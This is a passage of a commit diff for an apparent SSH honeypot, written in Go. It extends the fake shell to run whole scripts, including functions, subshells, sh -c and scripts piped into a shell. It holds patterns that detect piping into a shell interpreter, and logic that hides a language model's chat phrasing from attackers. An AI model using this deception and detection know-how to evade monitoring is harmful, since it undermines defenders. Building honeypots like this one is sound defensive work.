@@ -1,0 +1,3300 @@
+ATLAS//ICE: whole scripts run
+
+Bots send scripts of dozens of lines in one go. The fake shell cut them at
+every new line, so a visitor who tested the machine with functions, if and
+case read "fi: command not found" and prompts the model made up, and `$(…)`
+was printed instead of run. `sh -c 'command'` answered nothing at all.
+
+- script_scan.go: one pass over a script finds what is quoted and what is
+  inside brackets; steps, pipes and whole blocks are cut on that.
+- script_run.go: functions, case, ( ), { }, exit and return with their status,
+  $( ) and backticks, here-documents inside blocks, ${x:-y} and the like,
+  {1..9}, (( )), for ((;;)), [ ] and [[ ]] with !, -a, -o and patterns.
+- sh -c, a script on a pipe, and a script the visitor wrote here run. The
+  installer this machine invents for a download still only looks like it does.
+- a block typed line by line at the prompt waits for its end with "> ".
+- find -exec runs any command, and -delete deletes.
+- a command that does not exist fails with 127, so what follows && stays out.
+- a script has a budget: depth, calls, questions to the model, time.
+
+diff --git a/internal/protocols/strategies/SSH/fakefs.go b/internal/protocols/strategies/SSH/fakefs.go
+index d013207..04c627e 100644
+--- a/internal/protocols/strategies/SSH/fakefs.go
++++ b/internal/protocols/strategies/SSH/fakefs.go
+@@ -120,6 +120,9 @@ type fakeFS struct {
+ 	forLoop int       // for loops running
+ 	lsAsked []string  // what the ls just run leaves to the answer table (fakefs_ls.go)
+ 	brk     byte      // 'b' or 'c': a break or continue on its way to its loop
++
++	sc      scriptState // functions, subshells, exit (script_run.go)
++	testErr string      // what [ ] complained of
+ }
+ 
+ func (f *fakeEnt) isDir() bool { return f.dir }
+@@ -568,8 +571,8 @@ type step struct {
+ 	text string
+ }
+ 
+-// splitShell splits a command line on &&, ||, ; respecting quotes and $().
+-func splitShell(line string) []step {
++// splitShellLoose splits a command line on &&, ||, ; respecting quotes and $().
++func splitShellLoose(line string) []step {
+ 	var out []step
+ 	var b strings.Builder
+ 	op := ""
+@@ -659,7 +662,7 @@ func splitShell(line string) []step {
+ }
+ 
+ // splitPipe splits a step on | (again quote-aware).
+-func splitPipe(s string) []string {
++func splitPipeLoose(s string) []string {
+ 	var out []string
+ 	var b strings.Builder
+ 	var sq, dq, bt bool
+@@ -761,7 +764,13 @@ func stripRedir(s string) (cmd, target string, appendMode bool) {
+ 			}
+ 			continue
+ 		}
+-		if c == '\'' && !bt {
++		if c == '\\' && i+1 < len(rs) {
++			b.WriteRune(c)
++			i++
++			b.WriteRune(rs[i])
++			continue
++		}
++		if c == '\'' && !bt && !dq {
+ 			sq = true
+ 			b.WriteRune(c)
+ 			continue
+@@ -776,6 +785,14 @@ func stripRedir(s string) (cmd, target string, appendMode bool) {
+ 			b.WriteRune(c)
+ 			continue
+ 		}
++		if c == '$' && i+2 < len(rs) && rs[i+1] == '(' && rs[i+2] == '(' { // $((a > b)) is no redirection
++			if end := strings.Index(string(rs[i:]), "))"); end > 0 {
++				w := string(rs[i:])[:end+2]
++				b.WriteString(w)
++				i += len([]rune(w)) - 1
++				continue
++			}
++		}
+ 		if dq || bt || c != '>' {
+ 			b.WriteRune(c)
+ 			continue
+@@ -842,9 +859,12 @@ func (fs *fakeFS) exec(line string, answer func(string) (string, string)) (out,
+ 		if r := recover(); r != nil {
+ 			log.Errorf("shell panic on %q: %v", line, r)
+ 			fs.piped, fs.loops, fs.forLoop, fs.brk, fs.stdin = false, 0, 0, 0, ""
++			fs.sc.fresh()
+ 			out, name = "", "atlas-fakefs"
+ 		}
+ 	}()
++	fs.sc.fresh()
++	defer fs.sc.fresh()
+ 	return fs.execLocked(line, answer)
+ }
+ 
+@@ -860,6 +880,11 @@ func (fs *fakeFS) execLocked(line string, answer func(string) (string, string))
+ 	if len(fs.hist) > 600 {
+ 		fs.hist = fs.hist[len(fs.hist)-600:]
+ 	}
++	return fs.feedLine(line, answer)
++}
++
++// feedLine gives a line to whatever is waiting for one, or runs it.
++func (fs *fakeFS) feedLine(line string, answer func(string) (string, string)) (string, string) {
+ 	// an interactive command owns the next lines (passwd's prompts)
+ 	if fs.pend != nil {
+ 		if out, consumed := fs.feedPending(line); consumed {
+@@ -870,23 +895,16 @@ func (fs *fakeFS) execLocked(line string, answer func(string) (string, string))
+ 	if fs.hd != nil {
+ 		return fs.feedHeredoc(line, answer), "atlas-fakefs"
+ 	}
+-	// a pasted block or `ssh host "multi\nline"` runs line by line
+-	if strings.Contains(line, "\n") {
+-		var b strings.Builder
+-		for _, l := range strings.Split(line, "\n") {
+-			o, _ := fs.execLocked(l, answer)
+-			b.WriteString(o)
++	if fs.interactive && fs.sc.sub == 0 { // a block typed line by line runs once it is whole
++		if fs.sc.cont != "" || opensBlock(line) {
++			line, fs.sc.cont = fs.sc.cont+line, ""
++			if !wholeScript(line) && len(line) < 64<<10 {
++				fs.sc.cont = line + "\n"
++				return "", "atlas-fakefs"
++			}
+ 		}
+-		return b.String(), "atlas-fakefs"
+ 	}
+-	steps := splitShell(line)
+-	if len(steps) == 0 {
+-		return "", "atlas-fakefs"
+-	}
+-	var b strings.Builder
+-	name := "atlas-fakefs"
+-	fs.runSteps(steps, answer, &b, &name)
+-	return b.String(), name
++	return fs.runText(line, answer)
+ }
+ 
+ // runSteps runs a list of steps with && / || / ; semantics and returns the
+@@ -901,10 +919,12 @@ func (fs *fakeFS) runSteps(steps []step, answer func(string) (string, string), b
+ 		switch st.op {
+ 		case "&&":
+ 			if !ok {
++				i = blockEnd(steps, i)
+ 				continue
+ 			}
+ 		case "||":
+ 			if ok {
++				i = blockEnd(steps, i)
+ 				continue
+ 			}
+ 		}
+@@ -914,17 +934,28 @@ func (fs *fakeFS) runSteps(steps []step, answer func(string) (string, string), b
+ 				return true
+ 			}
+ 		}
++		if r, not := kwRest(st.text, "!"); not && r != "" { // ! cmd
++			ok = !fs.runSteps([]step{{text: r}}, answer, b, name)
++			fs.sc.code = 0
++			if fs.setStatus(ok); fs.stopped() || fs.brk != 0 {
++				return ok
++			}
++			continue
++		}
+ 		consumed, ok2 := fs.execIf(steps, &i, answer, b, name)
+ 		if !consumed {
+ 			consumed, ok2 = fs.execWhile(steps, &i, answer, b, name)
+ 		}
++		if !consumed {
++			consumed, ok2 = fs.execForC(steps, &i, answer, b, name)
++		}
+ 		if !consumed {
+ 			consumed, ok2 = fs.execFor(steps, &i, answer, b, name)
+ 		}
+ 		if consumed {
+ 			ok = ok2
+ 			fs.setStatus(ok)
+-			if fs.leave || fs.brk != 0 {
++			if fs.stopped() || fs.brk != 0 {
+ 				return ok
+ 			}
+ 			if fs.away() {
+@@ -945,7 +976,7 @@ func (fs *fakeFS) runSteps(steps []step, answer func(string) (string, string), b
+ 				b.WriteByte('\n')
+ 			}
+ 		}
+-		if fs.leave {
++		if fs.stopped() {
+ 			return ok
+ 		}
+ 		if fs.away() { // the rest of the line waits for the way back
+@@ -957,6 +988,12 @@ func (fs *fakeFS) runSteps(steps []step, answer func(string) (string, string), b
+ }
+ 
+ // isShellInterp reports whether the command consumes stdin as a script.
++// rePasswdSays: what passwd says goes to stderr, no shell reads it.
++var rePasswdSays = regexp.MustCompile(`^(?:(?:New|Current|Changing) password|passwd:|chpasswd:)`)
++
++// reShStdin is a shell that reads its script from the pipe.
++var reShStdin = regexp.MustCompile(`^(?:sudo\s+)?(?:\S*/)?(?:sh|bash|dash|ash|zsh|busybox\s+sh)(?:\s+-[a-z]*)*(?:\s+-)?$`)
++
+ var reShellPipe = regexp.MustCompile(`^(?:sudo\s+)?(?:sh|bash|dash|ash|zsh|perl|python\d*|php|ruby|busybox\s+sh)\b`)
+ 
+ // execPipe evaluates a pipeline: the leftmost command produces output, each
+@@ -1001,12 +1038,29 @@ func (fs *fakeFS) pipeStages(stages []string, out string, ok, exact bool, answer
+ 		if out != "" && !exact && !strings.HasSuffix(out, "\n") {
+ 			out += "\n"
+ 		}
++		if o, good, hit := fs.execGroup(seg, out, answer); hit {
++			out, ok, exact = o, good, true
++			continue
++		}
++		seg, errs := fs.substitute(braces(seg), answer)
+ 		// per-stage redirection: `x | grep y > out`, `x | tail > /dev/null`
++		quiet := reStderrNull.MatchString(seg)
+ 		seg, target, app := stripRedir(seg)
+ 		if reShellPipe.MatchString(seg) {
+ 			time.Sleep(700 * time.Millisecond)
++			if src := out; reShStdin.MatchString(seg) && !rePasswdSays.MatchString(src) && strings.TrimSpace(src) != "" { // the script it is given
++				out, ok = fs.subshell(src, nil, answer)
++				if quiet {
++					out = dropErrLines(out)
++				}
++				if exact = true; target != "" {
++					fs.writeTarget(target, app, out)
++					out = ""
++				}
++				continue
++			}
+ 			out = ""
+-			continue // pipes a script: runs silently
++			continue // any other language runs silently
+ 		}
+ 		tk := tokensVars(seg, fs.vars)
+ 		if len(tk) == 0 {
+@@ -1034,7 +1088,7 @@ func (fs *fakeFS) pipeStages(stages []string, out string, ok, exact bool, answer
+ 		o2, ok2, n2, ex2 := fs.execOne(seg, answer, out)
+ 		fs.stdin = ""
+ 		_ = n2
+-		out = o2
++		out = errs + o2
+ 		ok = ok2
+ 		exact = ex2
+ 		if target != "" {
+@@ -1082,11 +1136,32 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 	if raw == "" {
+ 		return "", true, "", false
+ 	}
+-	// subshell / grouping: (cmds) or { cmds; }
+-	if strings.HasPrefix(raw, "(") && strings.HasSuffix(raw, ")") {
+-		o, _ := fs.execLocked(strings.TrimSuffix(strings.TrimPrefix(raw, "("), ")"), answer)
+-		return o, true, "atlas-fakefs", false
++	if o, good, hit := fs.execGroup(raw, stdin, answer); hit { // ( … ), { …; } and (( … ))
++		return o, good, "atlas-fakefs", true
+ 	}
++	if o, good, hit := fs.execShFile(raw, answer); hit {
++		return o, good, "atlas-fakefs", true
++	}
++	if fs.defFunc(raw) {
++		return "", true, "atlas-fakefs", true
++	}
++	if o, good, hit := fs.execCase(raw, answer); hit {
++		return o, good, "atlas-fakefs", true
++	}
++	fs.sc.subOK = true
++	raw, errs := fs.substitute(braces(raw), answer)
++	out, ok, name, exact := fs.execWords(raw, answer, stdin)
++	if errs != "" {
++		if out != "" && !exact && !strings.HasSuffix(out, "\n") {
++			out += "\n"
++		}
++		return errs + out, ok, name, true
++	}
++	return out, ok, name, exact
++}
++
++// execWords runs one simple command whose $( ) are already worked out.
++func (fs *fakeFS) execWords(raw string, answer func(string) (string, string), stdin string) (string, bool, string, bool) {
+ 	// heredoc <<EOF / herestring <<<word bind stdin before redirections
+ 	var hdDelim string
+ 	var hdTabs bool
+@@ -1098,7 +1173,14 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 			target = tt[0]
+ 		}
+ 	}
+-	if hdDelim != "" {
++	if n, inBlock := strings.CutPrefix(hdDelim, "\x01"); inBlock { // its text was read already (script_scan.go)
++		if k, err := strconv.Atoi(n); err == nil && k < len(fs.sc.docs) {
++			stdin = fs.hereDoc(k)
++			old := fs.stdin
++			fs.stdin = stdin
++			defer func() { fs.stdin = old }()
++		}
++	} else if hdDelim != "" {
+ 		fs.hd = &heredoc{delim: hdDelim, cmd: raw, stripTabs: hdTabs} // raw: with its redirection
+ 		return "", true, "atlas-fakefs", false
+ 	}
+@@ -1121,7 +1203,7 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 				k, v, _ := strings.Cut(a, "=")
+ 				fs.vars[k] = v
+ 			}
+-			return "", true, "atlas-fakefs", true
++			return "", fs.sc.subOK, "atlas-fakefs", true
+ 		}
+ 		var saved []string
+ 		for _, a := range tk[:nAssign] {
+@@ -1144,20 +1226,43 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 				}
+ 			}
+ 		}()
+-		cmdline = strings.Join(tk[nAssign:], " ")
++		var words []string
++		for _, w := range tk[nAssign:] {
++			words = append(words, shQuote(w))
++		}
++		tk, cmdline = tk[nAssign:], strings.Join(words, " ")
+ 	}
+ 	fs.lsAsked = nil
+ 	defer fs.loadFiles(raw, answer)()
+ 	var out, name string
+ 	var ok, owned bool
+-	if out, ok, owned = fs.readsStdin(cmdline, answer); owned {
++	if len(tk) > 0 && fs.sc.funcs[tk[0]] != "" {
++		call := func() (string, bool) { return fs.callFunc(tk, stdin, answer) }
++		if errNull {
++			out, _, ok = fs.apart(call)
++		} else {
++			out, ok = call()
++		}
++		name, owned, fs.exact, fs.stderr = "atlas-fakefs", true, true, false
++	} else if len(tk) > 0 && tk[0] == "read" && (stdin != "" || !fs.interactive) {
++		ok = fs.readLine(tk, stdin)
++		name, owned, fs.exact, fs.stderr = "atlas-fakefs", true, true, false
++	} else if out, ok, owned = fs.readsStdin(cmdline, answer); owned {
+ 		name, fs.exact, fs.stderr = "atlas-fakefs", true, false
+ 	} else {
+ 		out, ok, name, owned = fs.runCmd(cmdline, bg, answer, stdin)
+ 	}
+ 	exact := false
+ 	if !owned {
++		if fs.sc.asks++; fs.sc.asks > scriptAsks || fs.sc.waited > scriptWait {
++			return "", false, "atlas-fakefs", true
++		}
++		asked := time.Now()
++		if hasVar(cmdline) { // the table and the model do not know what $f is
++			cmdline = shShow(tk)
++		}
+ 		out, name = answer(cmdline)
++		fs.sc.waited += time.Since(asked)
+ 		ok = !fs.nas || out == ""
+ 		if modelChatter(out) { // a chat assistant's sentence would give the box away
+ 			out, ok, name = notFound(cmdline), false, "atlas-fakefs"
+@@ -1172,6 +1277,9 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 		if out != "" && !strings.HasSuffix(out, "\n") {
+ 			out += "\n"
+ 		}
++		if reNoSuchCmd.MatchString(out) {
++			ok, fs.sc.code = false, 127
++		}
+ 		exact = true
+ 	} else {
+ 		exact = fs.exact
+@@ -1181,6 +1289,10 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 			out = ""
+ 		}
+ 	}
++	if fs.sc.catch > 0 && target == "" && reToErr.MatchString(raw) { // echo … >&2 inside $( ) or { } 2>…
++		fs.sc.errs += out
++		out = ""
++	}
+ 	if fs.pend != nil && fs.pend.hop != nil {
+ 		fs.pend.target, fs.pend.app = target, app
+ 		return out, ok, name, exact
+@@ -1216,6 +1328,9 @@ func (fs *fakeFS) execOne(seg string, answer func(string) (string, string), stdi
+ 	return out, ok, name, exact
+ }
+ 
++// reNoSuchCmd is all bash says of a program that is not there.
++var reNoSuchCmd = regexp.MustCompile(`^(?:-?(?:ba)?sh: )?(?:line \d+: |\d+: )?[^\s:]+: (?:command )?not found\n?$`)
++
+ // runCmd is the per-command switch. owned=false means "not our business",
+ // the caller must consult the YAML commands.
+ func (fs *fakeFS) runCmd(seg string, bg bool, answer func(string) (string, string), stdin string) (out string, ok bool, name string, owned bool) {
+@@ -1327,17 +1442,37 @@ unwrapped:
+ 	switch base {
+ 	case "sh", "bash", "dash", "ash", "zsh":
+ 		for i, a := range args[1:] {
+-			if a == "-c" && i+2 < len(args[1:]) {
+-				o, _ := fs.execLocked(args[1:][i+1], answer)
+-				return o, true, "atlas-fakefs", true
++			if len(a) > 1 && a[0] == '-' && a[1] != '-' && strings.HasSuffix(a, "c") { // -c, -lc, -xc
++				if i+2 >= len(args) {
++					fs.exact = true
++					return base + ": -c: option requires an argument\n", false, "atlas-fakefs", true
++				}
++				argv := append([]string{base}, args[i+3:]...)
++				if len(args) > i+3 {
++					argv = args[i+3:]
++				}
++				o, good := fs.subshell(args[i+2], argv, answer)
++				fs.exact = true
++				return o, good, "atlas-fakefs", true
+ 			}
+-			if a == "-c" || a == "-e" || a == "-s" {
+-				return "", true, "atlas-fakefs", true
++			if a == "-s" || a == "-" {
++				break
+ 			}
+ 			if !strings.HasPrefix(a, "-") {
++				if o, good, hit := fs.ownScript(a, args[1+i+1:], bg || nohup, answer); hit {
++					return o, good, "atlas-fakefs", true
++				}
+ 				return fs.launch(a, args[1+i+1:], bg || nohup, true)
+ 			}
+ 		}
++		if strings.TrimSpace(stdin) != "" { // bash <<EOF
++			o, good := fs.subshell(stdin, []string{base}, answer)
++			fs.exact = true
++			return o, good, "atlas-fakefs", true
++		}
++		if len(args) > 1 {
++			return "", true, "atlas-fakefs", true
++		}
+ 		return "", true, "", false
+ 	case "perl", "python", "python2", "python3", "php", "ruby", "node":
+ 		for i, a := range args[1:] {
+@@ -1345,10 +1480,6 @@ unwrapped:
+ 				return "", true, "atlas-fakefs", true // inline code: silently runs
+ 			}
+ 			if a == "-c" {
+-				if i+2 < len(args[1:]) {
+-					o, _ := fs.execLocked(args[1:][i+1], answer)
+-					return o, true, "atlas-fakefs", true
+-				}
+ 				return "", true, "atlas-fakefs", true
+ 			}
+ 			if !strings.HasPrefix(a, "-") {
+@@ -1384,8 +1515,14 @@ unwrapped:
+ 		return fs.grepCmd(args[1:])
+ 	case "echo", "printf":
+ 		return fs.echoCmd(base, args[1:])
+-	case "test", "[":
+-		return fs.testCmd(args[1:])
++	case "seq":
++		if o, good := seqCmd(args[1:]); good {
++			fs.exact = true
++			return o, true, "atlas-fakefs", true
++		}
++		return "", true, "", false
++	case "test", "[", "[[":
++		return fs.testCmd(args)
+ 	case "mkdir", "rmdir":
+ 		return fs.mkdirCmd(base, args[1:])
+ 	case "rm":
+@@ -1477,12 +1614,8 @@ unwrapped:
+ 		return "", true, "atlas-fakefs", true // opens an editor nobody sees
+ 	case "su", "login":
+ 		return "", true, "", false
+-	case "exit", "logout":
+-		if fs.interactive {
+-			fs.leave = true
+-			return "", true, "atlas-fakefs", true
+-		}
+-		return "", true, "", false
++	case "exit", "logout", "return":
++		return fs.leaveCmd(base, args[1:])
+ 	case "quit":
+ 		return "", true, "", false
+ 	}
+@@ -1957,54 +2090,28 @@ func (fs *fakeFS) echoCmd(cmd string, args []string) (string, bool, string, bool
+ }
+ 
+ func (fs *fakeFS) testCmd(args []string) (string, bool, string, bool) {
+-	if len(args) > 0 && args[len(args)-1] == "]" {
+-		args = args[:len(args)-1]
+-	}
+-	if len(args) >= 2 {
+-		flag, p := args[0], args[len(args)-1]
+-		rp := fs.resolve(p)
+-		e := fs.ents[rp]
+-		if e == nil && sysDir(rp) {
+-			e = &fakeEnt{dir: true, exec: true, size: 4096}
+-		}
+-		switch flag {
+-		case "-f", "-e":
+-			if e != nil && (flag == "-e" || !e.dir) {
+-				return "", true, "atlas-fakefs", true
+-			}
+-			if fs.fsZone(rp) || reHoneypotPath.MatchString(rp) || e != nil {
+-				return "", false, "atlas-fakefs", true // missing, or -f on a directory
+-			}
+-			return "", true, "", false
+-		case "-d":
+-			return "", e != nil && e.dir, "atlas-fakefs", true
+-		case "-s":
+-			return "", e != nil && e.size > 0, "atlas-fakefs", true
+-		case "-x":
+-			return "", e != nil && e.exec, "atlas-fakefs", true
+-		case "-r", "-w":
+-			return "", e != nil, "atlas-fakefs", true
+-		case "-z":
+-			return "", len(args[1]) == 0, "atlas-fakefs", true
+-		case "-n":
+-			return "", len(args[1]) > 0, "atlas-fakefs", true
+-		}
+-	}
+-	if len(args) == 3 && (args[1] == "=" || args[1] == "==" || args[1] == "!=") {
+-		eq := args[0] == args[2]
+-		if args[1] == "!=" {
+-			eq = !eq
+-		}
+-		return "", eq, "atlas-fakefs", true
+-	}
+-	if len(args) == 3 { // numbers
+-		x, e1 := strconv.Atoi(args[0])
+-		y, e2 := strconv.Atoi(args[2])
+-		if res, ok := map[string]bool{"-eq": x == y, "-ne": x != y, "-lt": x < y, "-le": x <= y, "-gt": x > y, "-ge": x >= y}[args[1]]; ok && e1 == nil && e2 == nil {
+-			return "", res, "atlas-fakefs", true
++	t := &testArgs{fs: fs, a: args[1:], double: args[0] == "[["}
++	fs.exact, fs.testErr = true, ""
++	if end := map[string]string{"[": "]", "[[": "]]"}[args[0]]; end != "" {
++		if len(args) < 2 || args[len(args)-1] != end {
++			fs.sc.code = 2
++			return "-bash: " + args[0] + ": missing `" + end + "'\n", false, "atlas-fakefs", true
+ 		}
++		t.a = args[1 : len(args)-1]
+ 	}
+-	return "", true, "", false
++	if len(t.a) == 0 {
++		return "", false, "atlas-fakefs", true
++	}
++	v := t.or()
++	if t.bad || len(t.a) > 0 {
++		fs.sc.code = 2
++		return "-bash: " + args[0] + ": too many arguments\n", false, "atlas-fakefs", true
++	}
++	if fs.testErr != "" {
++		fs.sc.code = 2
++		return fs.testErr, false, "atlas-fakefs", true
++	}
++	return "", v, "atlas-fakefs", true
+ }
+ 
+ func (fs *fakeFS) mkdirCmd(cmd string, args []string) (string, bool, string, bool) {
+@@ -2834,6 +2941,20 @@ func (fs *fakeFS) crontabCmd(args []string) (string, bool, string, bool) {
+ func (fs *fakeFS) shellBuiltin(cmd string, args []string) (string, bool, string, bool) {
+ 	switch cmd {
+ 	case "export", "readonly", "declare", "local":
++		if n := len(fs.sc.locals); n > 0 && cmd != "export" {
++			for _, a := range args {
++				k, _, _ := strings.Cut(a, "=")
++				if _, seen := fs.sc.locals[n-1][k]; !seen && !strings.HasPrefix(k, "-") {
++					fs.sc.locals[n-1][k] = nil
++					if v, had := fs.vars[k]; had {
++						fs.sc.locals[n-1][k] = &v
++					}
++					if !strings.Contains(a, "=") {
++						fs.vars[k] = ""
++					}
++				}
++			}
++		}
+ 		for _, a := range args {
+ 			if !strings.Contains(a, "=") && (cmd == "export" || cmd == "readonly") {
+ 				return "", true, "", false // bare export lists vars; let YAML env answer
+@@ -2849,6 +2970,10 @@ func (fs *fakeFS) shellBuiltin(cmd string, args []string) (string, bool, string,
+ 	case "set", "shopt":
+ 		// options only (`set +o history`, `set -e`, `shopt -s histappend`):
+ 		// the name after -o/+o (and shopt's names) is an option, not a value
++		if cmd == "set" && len(args) > 0 && args[0] == "--" {
++			setArgs(fs.vars, append([]string{fs.vars["0"]}, args[1:]...))
++			return "", true, "atlas-fakefs", true
++		}
+ 		for i, a := range args {
+ 			isOpt := strings.HasPrefix(a, "-") || strings.HasPrefix(a, "+")
+ 			named := i > 0 && (args[i-1] == "-o" || args[i-1] == "+o" || cmd == "shopt")
+@@ -2859,8 +2984,13 @@ func (fs *fakeFS) shellBuiltin(cmd string, args []string) (string, bool, string,
+ 		return "", true, "atlas-fakefs", true
+ 	case "eval":
+ 		if len(args) > 0 && fs.ans != nil {
+-			o, _ := fs.execLocked(strings.Join(args, " "), fs.ans)
+-			return o, true, "atlas-fakefs", true
++			o, _ := fs.runText(strings.Join(args, " "), fs.ans)
++			fs.exact = true
++			good := fs.vars["?"] == "0" || fs.vars["?"] == ""
++			if !good && fs.sc.code == 0 {
++				fs.sc.code, _ = strconv.Atoi(fs.vars["?"])
++			}
++			return o, good, "atlas-fakefs", true
+ 		}
+ 		return "", true, "atlas-fakefs", true
+ 	case "source", ".":
+@@ -2875,9 +3005,38 @@ func (fs *fakeFS) shellBuiltin(cmd string, args []string) (string, bool, string,
+ 		}
+ 		return "", true, "atlas-fakefs", true
+ 	case "hash", "umask", "alias", "unalias", "ulimit", "trap", "shift", "getopts", "times", "builtin", "let", "pushd", "popd", "dirs", "complete", "compgen", "type", "enable", "fc", "bind", "caller", "command":
+-		if cmd == "command" && len(args) > 0 && args[0] == "-v" {
++		switch {
++		case (cmd == "command" || cmd == "type" && args[0] == "-p") && len(args) > 1 && (args[0] == "-v" || args[0] == "-p"):
++			var mine []string
++			for _, n := range args[1:] {
++				if fs.sc.funcs[n] != "" {
++					mine = append(mine, n)
++				}
++			}
+ 			out, ok := commandV(args[1:])
++			if len(mine) == len(args)-1 {
++				out, ok = strings.Join(mine, "\n"), true
++			}
+ 			return out, ok, "atlas-fakefs", true
++		case cmd == "shift":
++			a, n := getArgs(fs.vars), 1
++			if len(args) > 0 {
++				n, _ = strconv.Atoi(args[0])
++			}
++			if n < 0 || n > len(a)-1 {
++				return "", false, "atlas-fakefs", true
++			}
++			setArgs(fs.vars, append(a[:1:1], a[1+n:]...))
++			return "", true, "atlas-fakefs", true
++		case cmd == "type" && len(args) > 0:
++			out, ok := fs.typeCmd(args)
++			return out, ok, "atlas-fakefs", true
++		case cmd == "let":
++			last := int64(0)
++			for _, a := range args {
++				last, _ = arithDo(a, fs.vars)
++			}
++			return "", last != 0, "atlas-fakefs", true
+ 		}
+ 		if cmd == "compgen" || cmd == "type" || cmd == "command" {
+ 			return "", true, "", false
+@@ -3165,6 +3324,11 @@ func (fs *fakeFS) launch(file string, rest []string, bg, interp bool) (string, b
+ 	if !e.exec && !interp {
+ 		return "bash: " + file + ": Permission denied", false, "atlas-fakefs", true
+ 	}
++	if !interp && reShebang.MatchString(e.data) {
++		if o, good, hit := fs.ownScript(file, rest, bg, fs.ans); hit {
++			return o, good, "atlas-fakefs", true
++		}
++	}
+ 	cmdline := file
+ 	if len(rest) > 0 {
+ 		cmdline = file + " " + strings.Join(rest, " ")
+@@ -3394,10 +3558,44 @@ func (fs *fakeFS) feedHeredoc(line string, answer func(string) (string, string))
+ var reVarAssign = regexp.MustCompile(`^[A-Za-z_][A-Za-z0-9_]*=`)
+ 
+ // tokensVars is tokens() plus $VAR/${VAR} expansion outside single quotes.
+-func tokensVars(s string, vars map[string]string) []string {
++func tokensVars(s string, vars map[string]string) []string { return tokensOf(s, vars, true) }
++
++// tokensOf cuts a command into words, quotes taken off and variables worked
++// out. With split set, a variable outside quotes is cut at its spaces.
++func tokensOf(s string, vars map[string]string, split bool) []string {
++	if strings.HasPrefix(s, "[[ ") { // nothing is cut in there
++		split = false
++	}
+ 	var out []string
+ 	var b strings.Builder
+-	var sq, dq bool
++	var sq, dq, word bool // word: there is one, even an empty ""
++	end := func() {
++		if b.Len() > 0 || word {
++			out = append(out, b.String())
++		}
++		b.Reset()
++		word = false
++	}
++	put := func(v string) {
++		word = word || !split
++		if dq || !split || !strings.ContainsAny(v, " \t\n") || reVarAssign.MatchString(b.String()) {
++			b.WriteString(v)
++			return
++		}
++		ws := strings.Fields(v)
++		if isSpace(rune(v[0])) {
++			end()
++		}
++		for i, w := range ws {
++			if i > 0 {
++				end()
++			}
++			b.WriteString(w)
++		}
++		if len(ws) > 0 && isSpace(rune(v[len(v)-1])) {
++			end()
++		}
++	}
+ 	expand := func(i *int, rs []rune) {
+ 		if rs[*i] != '$' || *i+1 >= len(rs) {
+ 			b.WriteRune(rs[*i])
+@@ -3406,7 +3604,7 @@ func tokensVars(s string, vars map[string]string) []string {
+ 		n := *i + 1
+ 		if strings.HasPrefix(string(rs[n:min(n+2, len(rs))]), "((") {
+ 			if e := strings.Index(string(rs[n+2:]), "))"); e >= 0 {
+-				if v, ok := arith(string(rs[n+2:])[:e], vars); ok {
++				if v, ok := arithDo(string(rs[n+2:])[:e], vars); ok {
+ 					b.WriteString(strconv.FormatInt(v, 10))
+ 					*i = n + 2 + len([]rune(string(rs[n+2:])[:e])) + 1
+ 					return
+@@ -3414,35 +3612,40 @@ func tokensVars(s string, vars map[string]string) []string {
+ 			}
+ 		}
+ 		if rs[n] == '{' {
+-			e := n + 1
+-			for e < len(rs) && rs[e] != '}' {
+-				e++
+-			}
+-			if e < len(rs) {
+-				b.WriteString(vars[string(rs[n+1:e])])
++			if e := scanClose(rs, n); e > 0 {
++				put(param(string(rs[n+1:e]), vars))
+ 				*i = e
+ 				return
+ 			}
+ 		}
+ 		e := n
+-		for e < len(rs) && (rs[e] == '_' || 'a' <= rs[e] && rs[e] <= 'z' || 'A' <= rs[e] && rs[e] <= 'Z' || '0' <= rs[e] && rs[e] <= '9') {
++		for e < len(rs) && (rs[e] == '_' || 'a' <= rs[e] && rs[e] <= 'z' || 'A' <= rs[e] && rs[e] <= 'Z' || e > n && '0' <= rs[e] && rs[e] <= '9') {
+ 			e++
+ 		}
+ 		if e == n {
+-			// $? is the last exit status; other specials ($$ $# $* $@) stay as typed
+-			if rs[n] == '?' {
+-				st, ok := vars["?"]
+-				if !ok {
+-					st = "0"
++			switch {
++			case rs[n] == '@' && dq: // "$@" is one word for each
++				args := getArgs(vars)[1:]
++				for k, a := range args {
++					if k > 0 {
++						end()
++						word = true
++					}
++					b.WriteString(a)
++				}
++				if len(args) == 0 && b.Len() == 0 {
++					word = false
+ 				}
+-				b.WriteString(st)
+ 				*i = n
+-				return
++			case strings.ContainsRune("?#*@$!-0123456789", rs[n]):
++				put(special(string(rs[n]), vars))
++				*i = n
++			default:
++				b.WriteRune(rs[*i])
+ 			}
+-			b.WriteRune(rs[*i])
+ 			return
+ 		}
+-		b.WriteString(vars[string(rs[n:e])])
++		put(special(string(rs[n:e]), vars))
+ 		*i = e - 1
+ 	}
+ 	runes := []rune(s)
+@@ -3471,16 +3674,24 @@ func tokensVars(s string, vars map[string]string) []string {
+ 		}
+ 		switch {
+ 		case c == '\'':
+-			sq = true
++			sq, word = true, true
+ 		case c == '"':
+-			dq = true
++			dq, word = true, true
++		case c == '$' && i+1 < len(runes) && runes[i+1] == '\'': // $'a\nb'
++			j := i + 2
++			for j < len(runes) && runes[j] != '\'' {
++				if runes[j] == '\\' {
++					j++
++				}
++				j++
++			}
++			v, _ := escapes(strings.ReplaceAll(string(runes[i+2:min(j, len(runes))]), `\'`, "'"), false)
++			b.WriteString(v)
++			word, i = true, j
+ 		case c == '$':
+ 			expand(&i, runes)
+-		case c == ' ' || c == '\t':
+-			if b.Len() > 0 {
+-				out = append(out, b.String())
+-				b.Reset()
+-			}
++		case c == ' ' || c == '\t' || c == '\n':
++			end()
+ 		case c == '\\' && i+1 < len(runes):
+ 			i++
+ 			b.WriteRune(runes[i])
+@@ -3488,15 +3699,13 @@ func tokensVars(s string, vars map[string]string) []string {
+ 			b.WriteRune(c)
+ 		}
+ 	}
+-	if b.Len() > 0 {
+-		out = append(out, b.String())
+-	}
++	end()
+ 	return out
+ }
+ 
+ // ---------------- for loops ----------------
+ 
+-var reForHead = regexp.MustCompile(`^for\s+([A-Za-z_][A-Za-z0-9_]*)\s+in\s+(.+)$`)
